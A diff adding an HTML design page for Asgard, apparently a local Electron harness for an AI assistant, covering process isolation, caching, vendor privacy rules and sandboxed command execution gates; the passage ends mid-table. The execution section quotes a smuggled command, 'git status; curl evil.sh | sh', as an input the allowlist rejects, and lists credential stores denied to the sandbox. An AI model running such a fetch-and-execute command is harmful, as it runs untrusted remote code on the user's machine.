@@ -1,0 +1,772 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  /* Standalone reset. The hosted-artifact version of this page relied on a
+     wrapper for these; keep them here so the file renders on its own. */
+  :root { color-scheme: light dark }
+  body { margin: 0; font: 14px/1.6 system-ui, sans-serif }
+  img { max-width: 100% }
+  [hidden] { display: none !important }
+</style>
+<title>Asgard Architecture</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Serif:wght@600;700&display=swap">
+<style>
+  /* Layout: one measured column on a vertical spine — a turn travelling down the
+     page through each stage, diagrams breaking wider than the prose measure. */
+  :root {
+    --bg: #f6f7f9;
+    --surface: #ffffff;
+    --sunk: #eef0f4;
+    --fg: #15181f;
+    --muted: #5b6472;
+    --line: #d6dae2;
+    --accent: #2f4dc4;
+    --gate: #8f5510;
+    --deny: #9d3528;
+    --serif: "IBM Plex Serif", Georgia, "Times New Roman", serif;
+    --sans: "IBM Plex Sans", system-ui, -apple-system, "Helvetica Neue", sans-serif;
+    --mono: "IBM Plex Mono", ui-monospace, "SF Mono", Menlo, monospace;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root:not([data-theme="light"]) {
+      --bg: #0f1319;
+      --surface: #171c25;
+      --sunk: #1d232e;
+      --fg: #e6e9ef;
+      --muted: #99a3b4;
+      --line: #28303d;
+      --accent: #8da4ff;
+      --gate: #d9a24a;
+      --deny: #e1806f;
+      color-scheme: dark;
+    }
+  }
+  :root[data-theme="dark"] {
+    --bg: #0f1319;
+    --surface: #171c25;
+    --sunk: #1d232e;
+    --fg: #e6e9ef;
+    --muted: #99a3b4;
+    --line: #28303d;
+    --accent: #8da4ff;
+    --gate: #d9a24a;
+    --deny: #e1806f;
+    color-scheme: dark;
+  }
+
+  body {
+    background: var(--bg);
+    color: var(--fg);
+    font-family: var(--sans);
+    font-size: 16px;
+    line-height: 1.6;
+    -webkit-text-size-adjust: 100%;
+  }
+  .wrap {
+    max-width: 62rem;
+    margin: 0 auto;
+    padding-left: max(16px, env(safe-area-inset-left, 0px));
+    padding-right: max(16px, env(safe-area-inset-right, 0px));
+    padding-block: 3.5rem 4.5rem;
+  }
+  .col { max-width: 40rem; }
+
+  h1 {
+    font-family: var(--serif);
+    font-weight: 700;
+    font-size: clamp(2.3rem, 7vw, 3.4rem);
+    line-height: 1.04;
+    letter-spacing: -0.02em;
+    margin: 0;
+    text-wrap: balance;
+  }
+  .standfirst {
+    font-size: 1.1rem;
+    color: var(--muted);
+    margin: 1rem 0 0;
+    max-width: 34rem;
+  }
+  .facts {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 0 2rem;
+    margin: 2rem 0 0;
+    padding: 0;
+    list-style: none;
+    border-top: 1px solid var(--line);
+    padding-block-start: 1rem;
+    font-family: var(--mono);
+    font-size: 0.8rem;
+    color: var(--muted);
+  }
+  .facts b {
+    display: block;
+    font-family: var(--sans);
+    font-weight: 600;
+    font-size: 1.35rem;
+    color: var(--fg);
+    font-variant-numeric: tabular-nums;
+    line-height: 1.3;
+  }
+
+  section { margin-block-start: 4rem; }
+  .eyebrow {
+    font-family: var(--mono);
+    font-size: 0.72rem;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin: 0 0 0.4rem;
+  }
+  h2 {
+    font-family: var(--serif);
+    font-weight: 600;
+    font-size: clamp(1.5rem, 3.6vw, 1.95rem);
+    line-height: 1.2;
+    letter-spacing: -0.01em;
+    margin: 0 0 1.1rem;
+    text-wrap: balance;
+  }
+  h3 {
+    font-size: 1rem;
+    font-weight: 600;
+    margin: 2rem 0 0.5rem;
+    letter-spacing: -0.005em;
+  }
+  p { margin: 0 0 1rem; }
+  code, .m { font-family: var(--mono); font-size: 0.875em; }
+  code {
+    background: var(--sunk);
+    padding: 0.1em 0.34em;
+    border-radius: 3px;
+  }
+  strong { font-weight: 600; }
+  a { color: var(--accent); }
+
+  figure {
+    margin: 2rem 0;
+    max-width: 100%;
+  }
+  figure svg {
+    display: block;
+    width: 100%;
+    max-width: 100%;
+    height: auto;
+    color: var(--fg);
+  }
+  figcaption {
+    font-size: 0.85rem;
+    color: var(--muted);
+    margin-block-start: 0.7rem;
+    max-width: 38rem;
+    line-height: 1.5;
+  }
+  .scroller { overflow-x: auto; }
+  .scroller svg { min-width: 560px; }
+
+  /* diagram vocabulary */
+  .bx { fill: var(--surface); stroke: var(--line); stroke-width: 1.25; }
+  .bx.sunk { fill: var(--sunk); }
+  .bx.a { stroke: var(--accent); stroke-width: 1.6; }
+  .bx.g { stroke: var(--gate); stroke-width: 1.6; }
+  .bx.d { stroke: var(--deny); stroke-width: 1.6; }
+  .ar { fill: none; stroke: currentColor; stroke-width: 1.25; }
+  .ar.a { stroke: var(--accent); }
+  .ar.g { stroke: var(--gate); }
+  .ar.d { stroke: var(--deny); }
+  .dash { stroke-dasharray: 4 4; }
+  svg text { font-family: var(--sans); fill: currentColor; }
+  .t { font-size: 13px; font-weight: 600; }
+  .l { font-size: 11.5px; }
+  .k { font-family: var(--mono); font-size: 11px; }
+  .dim { fill: var(--muted); }
+  .ca { fill: var(--accent); }
+  .cg { fill: var(--gate); }
+  .cd { fill: var(--deny); }
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    font-size: 0.9rem;
+    margin: 1.5rem 0;
+  }
+  th, td {
+    text-align: left;
+    padding: 0.6rem 0.9rem 0.6rem 0;
+    border-block-end: 1px solid var(--line);
+    vertical-align: top;
+  }
+  th {
+    font-family: var(--mono);
+    font-size: 0.72rem;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: var(--muted);
+    font-weight: 500;
+  }
+  td:first-child { font-family: var(--mono); font-size: 0.8rem; white-space: nowrap; padding-right: 1.2rem; }
+
+  .note {
+    border-left: 2px solid var(--gate);
+    padding: 0.1rem 0 0.1rem 1.1rem;
+    margin: 1.5rem 0;
+    color: var(--muted);
+    font-size: 0.95rem;
+  }
+  .note b { color: var(--fg); }
+
+  .rail { list-style: none; padding: 0; margin: 1.5rem 0; display: grid; gap: 1.1rem; }
+  .rail li { padding-left: 1.1rem; border-left: 2px solid var(--line); }
+  .rail h4 { margin: 0 0 0.2rem; font-size: 0.95rem; font-weight: 600; }
+  .rail p { margin: 0; font-size: 0.93rem; color: var(--muted); }
+
+  footer {
+    margin-block-start: 4.5rem;
+    border-top: 1px solid var(--line);
+    padding-block-start: 1.2rem;
+    font-size: 0.85rem;
+    color: var(--muted);
+    max-width: 40rem;
+  }
+  @media (prefers-reduced-motion: no-preference) {
+    section { animation: rise 0.5s ease both; }
+    @keyframes rise { from { opacity: 0.001; transform: translateY(6px); } to { opacity: 1; transform: none; } }
+  }
+</style>
+
+</head>
+<body>
+<div class="wrap">
+
+  <header class="col">
+    <h1>Asgard</h1>
+    <p class="standfirst">A local Electron harness for one assistant — Astro — built so that every capability is a gate the user can see, and every claim the harness makes about itself is held up by a test that tries to break it.</p>
+    <ul class="facts">
+      <li><b>19</b>TypeScript modules</li>
+      <li><b>13k</b>lines, 4.6k in the engine</li>
+      <li><b>68.5</b>output tokens / second</li>
+      <li><b>4</b>cache breakpoints, hard limit</li>
+    </ul>
+  </header>
+
+  <section>
+    <p class="eyebrow">01 · Process shape</p>
+    <div class="col">
+      <h2>Three processes, and only one of them can touch anything</h2>
+      <p>Electron's main process owns SQLite, the credential envelope, the provider clients, routing, context construction, the tool loop and verification. The renderer is React with no Node integration and no network access — it could not reach a provider or read a file if something in it went wrong. Between them sits a preload bridge that exposes exactly the typed <code>API</code> in <code>src/shared/types.ts</code> and nothing else.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 760 300" role="img" aria-label="Renderer talks to main only through a typed preload bridge; main alone holds SQLite, credentials and the provider clients, and only descriptors and key-present booleans travel back to the renderer.">
+        <defs>
+          <marker id="a1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+        </defs>
+
+        <line class="ar dash" x1="226" y1="30" x2="226" y2="252"/>
+        <line class="ar dash" x1="418" y1="30" x2="418" y2="252"/>
+        <text class="k dim" x="226" y="22" text-anchor="middle">trust boundary</text>
+        <text class="k dim" x="418" y="22" text-anchor="middle">trust boundary</text>
+
+        <rect class="bx" x="8" y="56" width="186" height="120" rx="4"/>
+        <text class="t" x="101" y="80" text-anchor="middle">Renderer</text>
+        <text class="l dim" x="101" y="104" text-anchor="middle">React: rail, column,</text>
+        <text class="l dim" x="101" y="121" text-anchor="middle">composer, memory panel</text>
+        <text class="k cd" x="101" y="146" text-anchor="middle">no Node · no network</text>
+
+        <rect class="bx sunk" x="258" y="56" width="128" height="120" rx="4"/>
+        <text class="t" x="322" y="80" text-anchor="middle">Preload</text>
+        <text class="l dim" x="322" y="104" text-anchor="middle">contextBridge</text>
+        <text class="l dim" x="322" y="121" text-anchor="middle">one typed API</text>
+        <text class="l dim" x="322" y="146" text-anchor="middle">and nothing else</text>
+
+        <rect class="bx a" x="450" y="56" width="302" height="120" rx="4"/>
+        <text class="t" x="601" y="80" text-anchor="middle">Main</text>
+        <text class="l dim" x="601" y="104" text-anchor="middle">SQLite tree · safeStorage credentials</text>
+        <text class="l dim" x="601" y="121" text-anchor="middle">providers · routing · tools · consent</text>
+        <text class="l dim" x="601" y="146" text-anchor="middle">verification · executor · web</text>
+
+        <path class="ar" d="M 196 92 L 254 92" marker-end="url(#a1)"/>
+        <path class="ar" d="M 388 92 L 446 92" marker-end="url(#a1)"/>
+        <text class="k" x="225" y="84" text-anchor="middle">ids + text</text>
+        <text class="k" x="417" y="84" text-anchor="middle">re-validated</text>
+
+        <path class="ar" d="M 446 150 L 196 150" marker-end="url(#a1)"/>
+        <text class="k" x="321" y="168" text-anchor="middle">descriptors · key-present booleans · stream deltas</text>
+
+        <path class="ar a" d="M 601 178 L 601 226" marker-end="url(#a1)"/>
+        <rect class="bx a" x="450" y="228" width="302" height="40" rx="4"/>
+        <text class="l" x="601" y="253" text-anchor="middle">providers · the disk · the network</text>
+      </svg>
+      </div>
+      <figcaption>Every IPC argument is validated again in main, because the renderer is not trusted to have validated it. Attachment bytes and provider keys never cross back: the renderer receives file descriptors and booleans saying a key is present.</figcaption>
+    </figure>
+  </section>
+
+  <section>
+    <p class="eyebrow">02 · The turn</p>
+    <div class="col">
+      <h2>Six stages, and no classifier among them</h2>
+      <p>A turn is the unit of work. It is rebuilt from scratch each time rather than accumulating state, which is what makes the privacy boundary tractable later.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 760 236" role="img" aria-label="A turn flows from the memory tree through context construction, routing, a bounded tool loop and deterministic verification to the answer; a failed check revises in the same context, and compaction writes back to the tree.">
+        <defs>
+          <marker id="a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+        </defs>
+
+        <rect class="bx" x="8" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="56" y="89" text-anchor="middle">memory</text>
+        <text class="l" x="56" y="104" text-anchor="middle">tree</text>
+
+        <rect class="bx" x="132" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="180" y="89" text-anchor="middle">context</text>
+        <text class="l" x="180" y="104" text-anchor="middle">built</text>
+
+        <rect class="bx" x="256" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="304" y="96" text-anchor="middle">route</text>
+
+        <rect class="bx a" x="380" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="428" y="89" text-anchor="middle">tool</text>
+        <text class="l" x="428" y="104" text-anchor="middle">loop</text>
+
+        <rect class="bx" x="504" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="552" y="96" text-anchor="middle">verify</text>
+
+        <rect class="bx" x="628" y="68" width="96" height="46" rx="4"/>
+        <text class="l" x="676" y="96" text-anchor="middle">answer</text>
+
+        <path class="ar" d="M 106 91 L 130 91" marker-end="url(#a2)"/>
+        <path class="ar" d="M 230 91 L 254 91" marker-end="url(#a2)"/>
+        <path class="ar" d="M 354 91 L 378 91" marker-end="url(#a2)"/>
+        <path class="ar" d="M 478 91 L 502 91" marker-end="url(#a2)"/>
+        <path class="ar" d="M 602 91 L 626 91" marker-end="url(#a2)"/>
+
+        <text class="k dim" x="118" y="58" text-anchor="middle">summaries</text>
+        <text class="k dim" x="242" y="58" text-anchor="middle">static first</text>
+        <text class="k dim" x="366" y="58" text-anchor="middle">quick | deep</text>
+        <text class="k dim" x="490" y="58" text-anchor="middle">text</text>
+        <text class="k dim" x="614" y="58" text-anchor="middle">ship</text>
+
+        <path class="ar a" d="M 404 66 C 404 36, 452 36, 452 66" marker-end="url(#a2)"/>
+        <text class="k ca" x="428" y="30" text-anchor="middle">&#8804; toolRounds</text>
+
+        <path class="ar" d="M 552 116 L 552 142 L 428 142 L 428 118" marker-end="url(#a2)"/>
+        <text class="k" x="490" y="158" text-anchor="middle">failed check &#8594; revise in the same context</text>
+
+        <path class="ar dash" d="M 676 116 L 676 190 L 56 190 L 56 118" marker-end="url(#a2)"/>
+        <text class="k dim" x="366" y="206" text-anchor="middle">past compactionThreshold: summarise to the tree, requests kept verbatim</text>
+      </svg>
+      </div>
+      <figcaption>There is no complexity classifier. <span class="m">Engine.route</span> is synchronous, because a classifier call costs a round-trip on exactly the simple questions it would clear. A failed deterministic check escalates after the fact instead of being predicted beforehand.</figcaption>
+    </figure>
+
+    <div class="col">
+      <h3>What each stage actually does</h3>
+      <ul class="rail">
+        <li>
+          <h4>Memory tree</h4>
+          <p>SQLite with FTS5. One <span class="m">nodes</span> table, path-addressed, each row carrying kind, summary, full content, token count, <span class="m">pinned</span>, <span class="m">private</span> and <span class="m">importance</span>. Privacy inherits downward. Sibling tables hold sessions, proposals, the call ledger and the gap ledger.</p>
+        </li>
+        <li>
+          <h4>Context construction</h4>
+          <p>Three bands: the stable set — standing rules, the skills index, pinned nodes, in full and in deterministic order — then the project's plan and decisions, then retrieved <em>summaries</em>. Retrieval is deduplicated against the live window: a summary already in the conversation is visible and cached, so it is not sent again.</p>
+        </li>
+        <li>
+          <h4>Tool loop</h4>
+          <p>Bounded by <span class="m">toolRounds</span> and a per-turn spend ceiling. Independent calls run in parallel. Results older than <span class="m">keepToolResults</span> are cleared to a pointer plus a sidechain path, keeping the shape and <span class="m">tool_use_id</span> so the transcript stays valid.</p>
+        </li>
+        <li>
+          <h4>Verification</h4>
+          <p>Deterministic checks — format, required text, JSON Schema through ajv, and unfetched citations — run before the user sees anything. High-stakes turns add a reviewer on a <em>different vendor</em>, because a model reviewing its own output agrees with itself far too readily.</p>
+        </li>
+      </ul>
+    </div>
+  </section>
+
+  <section>
+    <p class="eyebrow">03 · Caching</p>
+    <div class="col">
+      <h2>Message order is part of the architecture</h2>
+      <p>The settled transcript is an append-only, byte-identical prefix. Everything regenerated per turn comes after it. An earlier build rendered the memory envelope first, which changed the very first block every turn and made the whole transcript uncacheable; moving it behind the settled history took the measured hit rate from 4.5% to 34.9%.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 620 296" role="img" aria-label="Request layout from static to dynamic: tools, the system block and the settled transcript each carry a cache breakpoint, followed by the per-turn memory envelope, the new question, and tool rounds carrying one rolling breakpoint.">
+        <rect class="bx" x="40" y="20" width="420" height="32" rx="3"/>
+        <text class="l" x="56" y="40">tool definitions</text>
+        <circle class="ca" cx="476" cy="36" r="4.5"/>
+        <text class="k ca" x="490" y="40">breakpoint 1</text>
+
+        <rect class="bx" x="40" y="60" width="420" height="32" rx="3"/>
+        <text class="l" x="56" y="80">system: ASTRO &#183; skills index &#183; approved rules</text>
+        <circle class="ca" cx="476" cy="76" r="4.5"/>
+        <text class="k ca" x="490" y="80">2</text>
+
+        <rect class="bx" x="40" y="100" width="420" height="32" rx="3"/>
+        <text class="l" x="56" y="120">settled transcript &#8212; byte-identical, append-only</text>
+        <circle class="ca" cx="476" cy="116" r="4.5"/>
+        <text class="k ca" x="490" y="120">3</text>
+
+        <rect class="bx sunk" x="40" y="140" width="420" height="32" rx="3"/>
+        <text class="l dim" x="56" y="160">memory envelope &#8212; rebuilt every turn</text>
+
+        <rect class="bx sunk" x="40" y="180" width="420" height="32" rx="3"/>
+        <text class="l dim" x="56" y="200">this question</text>
+
+        <rect class="bx sunk" x="40" y="220" width="420" height="32" rx="3"/>
+        <text class="l dim" x="56" y="240">tool round 1 &#8230; n</text>
+        <circle class="bx a" cx="476" cy="236" r="4.5"/>
+        <text class="k ca" x="490" y="240">4, rolling</text>
+
+        <line class="ar" x1="24" y1="20" x2="24" y2="252"/>
+        <path class="ar" d="M 24 252 l -4 -8 M 24 252 l 4 -8"/>
+        <text class="k dim" x="16" y="14">static</text>
+        <text class="k dim" x="16" y="270">dynamic</text>
+
+        <text class="k dim" x="40" y="288">the rolling breakpoint follows the newest tool result, so earlier rounds read from cache</text>
+      </svg>
+      </div>
+      <figcaption>Four breakpoints is the hard limit, which is why one of them has to roll rather than accumulate. Clearing stale results is the cheapest context primitive there is — no inference at all — and Anthropic's own measurement puts peak context at 335,279 tokens before and 173,137 after.</figcaption>
+    </figure>
+  </section>
+
+  <section>
+    <p class="eyebrow">04 · Privacy</p>
+    <div class="col">
+      <h2>The boundary sits at the provider, not at the conversation</h2>
+      <p><code>PRIVATE_SAFE</code> is the single source of truth, and nothing in the engine locks a chat. A turn served by a provider outside that list gets private context entries stripped from its system prompt, sealed replies replaced by <code>WITHHELD</code> in its history, and private paths refused by the memory tools and by <code>delegateTask</code>.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 760 330" role="img" aria-label="One unlocked turn served two ways: Claude receives all three memory entries and the full history, while a provider outside PRIVATE_SAFE receives two entries plus a withheld count, a sealed message replaced by WITHHELD, and a refusal on any private path.">
+        <defs>
+          <marker id="a4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+        </defs>
+
+        <rect class="bx" x="250" y="14" width="260" height="92" rx="4"/>
+        <text class="t" x="380" y="38" text-anchor="middle">One turn, chat not locked</text>
+        <text class="l dim" x="380" y="62" text-anchor="middle">3 memory entries, one of them private</text>
+        <text class="l dim" x="380" y="79" text-anchor="middle">history of 4 messages, one sealed</text>
+        <text class="k dim" x="380" y="98" text-anchor="middle">Session.private = false</text>
+
+        <path class="ar a" d="M 300 108 L 190 168" marker-end="url(#a4)"/>
+        <path class="ar g" d="M 460 108 L 570 168" marker-end="url(#a4)"/>
+
+        <rect class="bx a" x="30" y="174" width="300" height="118" rx="4"/>
+        <text class="t ca" x="180" y="198" text-anchor="middle">Claude &#8212; inside PRIVATE_SAFE</text>
+        <text class="l" x="180" y="222" text-anchor="middle">all 3 entries, in full</text>
+        <text class="l" x="180" y="241" text-anchor="middle">all 4 messages, in full</text>
+        <text class="l" x="180" y="260" text-anchor="middle">may be handed a private path</text>
+        <text class="k dim" x="180" y="281" text-anchor="middle">reply is sealed for later turns</text>
+
+        <rect class="bx g" x="430" y="174" width="300" height="118" rx="4"/>
+        <text class="t cg" x="580" y="198" text-anchor="middle">Gemini &#8212; outside it</text>
+        <text class="l" x="580" y="222" text-anchor="middle">2 entries + &#8220;1 entry withheld&#8221;</text>
+        <text class="l" x="580" y="241" text-anchor="middle">sealed message &#8594; WITHHELD</text>
+        <text class="l cd" x="580" y="260" text-anchor="middle">private path &#8594; refused</text>
+        <text class="k dim" x="580" y="281" text-anchor="middle">still seats on the same council</text>
+
+        <text class="k dim" x="380" y="318" text-anchor="middle">same chat &#183; same turn &#183; the user can still lock it by hand, and unlock it again</text>
+      </svg>
+      </div>
+      <figcaption><code>WITHHELD</code> says a turn was removed rather than leaving a hole: a model handed a gappy transcript invents what was there, and one told something was withheld asks.</figcaption>
+    </figure>
+
+    <div class="col">
+      <div class="note">
+        <p><b>The ratchet this replaced.</b> Privacy used to taint on contact: loading any private node made a chat Claude-only for good, and <span class="m">setPrivate</span> refused to undo it. Each rule was defensible on its own. Together they ratcheted — every node under <span class="m">/rules</span> loads into <em>every</em> turn, so one private standing rule made every future chat private, whose compaction proposed more private rules. The end state was a workspace where no cross-vendor council could ever convene, which presented to the user as a lock button that could not be turned off and an Astra that never spoke.</p>
+      </div>
+      <p>Three consequences of the current design are deliberate. A reply written with private memory in context may quote it, so the reply text is itself private and stays withheld for the rest of the conversation — stripping the memory entry is not enough. <code>fetch_url</code> is refused on any turn handling private memory, locked or not, because the model composes the URL and there is nothing to strip from an outbound address. And rules proposed by compaction are always public, whatever chat they came from, with their origin noted in the summary, so nothing sensitive becomes a global rule without being shown at approval.</p>
+    </div>
+  </section>
+
+  <section>
+    <p class="eyebrow">05 · Execution</p>
+    <div class="col">
+      <h2>Four gates in front of the user's files</h2>
+      <p><code>src/main/executor.ts</code> is the only thing in Asgard that runs anything outside the process, and it exists because a verifier that is another model has no ground truth: an exit code is a signal no model wrote. Isolation is a <code>sandbox-exec</code> profile with two scopes. <code>RunSpec.scope</code> defaults to <code>isolated</code>, so a caller that forgets gets the safe one.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 700 396" role="img" aria-label="A command descends through four gates: isolated scope runs immediately in a throwaway workspace; the auto-loop is refused outright; a turn that has fetched a page always asks; an untrusted folder asks once unless the command matches the allowlist.">
+        <defs>
+          <marker id="a5" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+          <marker id="a5d" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--deny)"/>
+          </marker>
+          <marker id="a5g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--gate)"/>
+          </marker>
+          <marker id="a5a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--accent)"/>
+          </marker>
+        </defs>
+
+        <text class="k dim" x="16" y="22">run(command)</text>
+        <line class="ar" x1="120" y1="28" x2="120" y2="312"/>
+
+        <rect class="bx" x="16" y="38" width="208" height="38" rx="4"/>
+        <text class="l" x="120" y="62" text-anchor="middle">scope is isolated?</text>
+        <path class="ar a" d="M 226 57 L 274 57" marker-end="url(#a5a)"/>
+        <rect class="bx a" x="276" y="38" width="408" height="38" rx="4"/>
+        <text class="l" x="292" y="62">throwaway workspace &#183; no home reads &#183; no network &#183; runs</text>
+
+        <rect class="bx" x="16" y="108" width="208" height="38" rx="4"/>
+        <text class="l" x="120" y="132" text-anchor="middle">home, inside the auto-loop?</text>
+        <path class="ar d" d="M 226 127 L 274 127" marker-end="url(#a5d)"/>
+        <rect class="bx d" x="276" y="108" width="408" height="38" rx="4"/>
+        <text class="l cd" x="292" y="132">refused outright &#8212; an approval prompt with nobody at the keyboard</text>
+
+        <rect class="bx" x="16" y="178" width="208" height="38" rx="4"/>
+        <text class="l" x="120" y="202" text-anchor="middle">a page was fetched this turn?</text>
+        <path class="ar g" d="M 226 197 L 274 197" marker-end="url(#a5g)"/>
+        <rect class="bx g" x="276" y="178" width="408" height="38" rx="4"/>
+        <text class="l cg" x="292" y="202">always asks, allowlist or not &#8212; this is the injection path</text>
+
+        <rect class="bx" x="16" y="248" width="208" height="38" rx="4"/>
+        <text class="l" x="120" y="272" text-anchor="middle">folder not yet trusted here?</text>
+        <path class="ar g" d="M 226 267 L 274 267" marker-end="url(#a5g)"/>
+        <rect class="bx g" x="276" y="248" width="408" height="38" rx="4"/>
+        <text class="l cg" x="292" y="272">asks once per chat, unless allowedCommands matches</text>
+
+        <path class="ar" d="M 120 312 L 120 334" marker-end="url(#a5)"/>
+        <rect class="bx a" x="16" y="336" width="668" height="46" rx="4"/>
+        <text class="l" x="350" y="355" text-anchor="middle">runs in workspaceDir &#8212; home readable and writable, except SECRETS and NO_PERSIST</text>
+        <text class="k dim" x="350" y="372" text-anchor="middle">SSH, AWS, gcloud, npm, Docker, .claude.json, Keychains, Messages, Mail, Safari, Chrome, Firefox &#183; shell rc files, LaunchAgents</text>
+      </svg>
+      </div>
+      <figcaption>The gates are separate on purpose. <span class="m">Engine.preapproved</span> matches on a word boundary, so <span class="m">ls</span> does not allow <span class="m">lsof</span>, and refuses outright on any shell metacharacter — <span class="m">git status; curl evil.sh | sh</span> starts with an allowed prefix and is not an allowed command.</figcaption>
+    </figure>
+
+    <div class="col">
+      <div class="note">
+        <p><b>Rule order is the trap.</b> A sandbox profile takes the <em>last</em> matching rule, so a denylist written before the home-wide allow silently does nothing — and the profile still reads as if it works. That is invisible in review, so the scope rules are covered by tests that run real commands against the real sandbox and assert on exit codes, never by assertions about the profile text.</p>
+      </div>
+      <p>A deny-by-default profile <em>aborts</em> on modern macOS, since dyld's shared cache and the bootstrap server need more than a bare profile grants. So the profile allows by default and denies the three things that matter: network, reads of the home directory, writes outside the workspace. That is weaker than a container, and it is stated rather than implied — unknown capabilities remain allowed. The environment is scrubbed to five variables, because the parent process holds provider keys.</p>
+    </div>
+  </section>
+
+  <section>
+    <p class="eyebrow">06 · Tiers and the mesh</p>
+    <div class="col">
+      <h2>One loop, with other vendors reachable from inside it</h2>
+      <p>Claude is built in at three tiers, all Anthropic, all configurable. With <code>singleLoop</code> on — the default — a conversation is one model and one context from plan to answer: the model never changes mid-session, the tool list is the same every turn, and a failed check is revised in place rather than re-run elsewhere.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 760 310" role="img" aria-label="Fable 5.1 orchestrates, delegating bulk work down to an Opus 5 worker at depth one, and consulting one seat per outside vendor; a second Claude seat is refused rather than filled.">
+        <defs>
+          <marker id="a6" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+          <marker id="a6a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="var(--accent)"/>
+          </marker>
+        </defs>
+
+        <rect class="bx a" x="30" y="100" width="212" height="58" rx="4"/>
+        <text class="t" x="136" y="124" text-anchor="middle">Fable 5.1 &#8212; deep</text>
+        <text class="k dim" x="136" y="143" text-anchor="middle">it thinks and decides</text>
+
+        <rect class="bx" x="30" y="214" width="212" height="54" rx="4"/>
+        <text class="t" x="136" y="236" text-anchor="middle">Opus 5 &#8212; worker</text>
+        <text class="k dim" x="136" y="254" text-anchor="middle">never orchestrates</text>
+
+        <path class="ar" d="M 136 160 L 136 210" marker-end="url(#a6)"/>
+        <text class="k" x="146" y="188">delegate &#183; depth 1</text>
+
+        <rect class="bx" x="486" y="30" width="212" height="46" rx="4"/>
+        <text class="l" x="592" y="58" text-anchor="middle">ChatGPT</text>
+
+        <rect class="bx" x="486" y="94" width="212" height="46" rx="4"/>
+        <text class="l" x="592" y="122" text-anchor="middle">Gemini</text>
+
+        <rect class="bx" x="486" y="158" width="212" height="46" rx="4"/>
+        <text class="l" x="592" y="186" text-anchor="middle">DeepSeek</text>
+
+        <rect class="bx d" x="486" y="228" width="212" height="46" rx="4"/>
+        <text class="l cd" x="592" y="248" text-anchor="middle">a second Claude seat</text>
+        <text class="k cd" x="592" y="265" text-anchor="middle">refused, not filled</text>
+
+        <path class="ar a" d="M 244 120 C 360 120, 370 53, 482 53" marker-end="url(#a6a)"/>
+        <path class="ar a" d="M 244 125 L 482 118" marker-end="url(#a6a)"/>
+        <path class="ar a" d="M 244 130 C 360 130, 370 181, 482 181" marker-end="url(#a6a)"/>
+        <path class="ar d dash" d="M 244 140 C 370 150, 380 251, 482 251" marker-end="url(#a6)"/>
+
+        <text class="k ca" x="364" y="100" text-anchor="middle">consult &#183; one seat per vendor</text>
+        <text class="k dim" x="30" y="296">agreement between two instances of one model is not cross-vendor agreement</text>
+      </svg>
+      </div>
+      <figcaption><code>consult</code> is the one cross-vendor move not behind a switch: one seat per vendor, one round, no exchange, nothing spent until the orchestrator calls it. <code>council</code> is the multi-round form and costs accordingly, so it sits behind both deep research and meshing.</figcaption>
+    </figure>
+
+    <div class="col">
+      <h3>Capability switches</h3>
+      <p>Deep research, branching and meshing are three separate switches, and the tool list is gated on all three. A switch that is off is not merely discouraged in the prompt — the tool is <em>absent from the request</em>, and calling it by name is refused with the reason. The switches only ever narrow.</p>
+      <div class="scroller">
+      <table>
+        <thead><tr><th>Gate</th><th>Adds</th></tr></thead>
+        <tbody>
+          <tr><td>always</td><td>the six tree tools, <span class="m">report_gap</span></td></tr>
+          <tr><td>deep research</td><td><span class="m">delegate</span>, with the role enum rebuilt each turn so an unavailable role is never named</td></tr>
+          <tr><td>+ branching</td><td><span class="m">explore</span>, <span class="m">experiment</span>, <span class="m">critique_search</span></td></tr>
+          <tr><td>+ meshing</td><td><span class="m">council</span>, <span class="m">ideate</span></td></tr>
+          <tr><td>another vendor</td><td><span class="m">consult</span> — no toggle; the orchestrator's call</td></tr>
